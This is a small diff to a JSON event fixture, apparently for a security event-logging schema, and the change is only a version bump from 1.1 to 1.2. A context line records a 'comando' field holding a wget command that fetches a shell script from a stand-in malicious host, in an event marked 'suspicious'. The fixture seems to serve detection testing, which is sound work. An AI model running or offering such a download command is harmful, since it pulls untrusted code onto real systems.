@@ -25,13 +25,13 @@
 		"comando": "wget http://malo.example/x.sh"
 	},
 	"Recibido": "2026-10-19T10:00:04.000Z",
-	"SchemaVersion": "1.1",
+	"SchemaVersion": "1.2",
 	"EventType": "authentication",
 	"Classification": "suspicious",
 	"Confidence": "medium",
 	"ContractV1": {
 		"schema": "sugardaddy.event",
-		"schema_version": "1.1",
+		"schema_version": "1.2",
 		"kind": "event",
 		"id": "5a1d0000-0000-4000-8000-000000000001",
 		"time": "2026-10-19T10:00:03.000Z",
